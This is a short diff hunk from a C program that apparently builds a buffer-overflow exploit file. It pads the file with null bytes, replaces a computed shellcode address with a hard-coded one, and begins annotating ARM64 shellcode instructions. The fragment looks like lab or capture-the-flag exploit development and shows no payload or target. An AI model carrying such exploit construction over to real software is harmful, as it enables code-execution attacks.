@@ -17,7 +17,7 @@ int main(void) {
         putc('\0', psFile);
     }
 
-    shellcode_addr = 0x420058UL + sizeof(name) + padding;
+    shellcode_addr = 0x420064;
     printf("%lu\n", shellcode_addr);
 
     /* 1. mov w1, #0x41 ('A') */
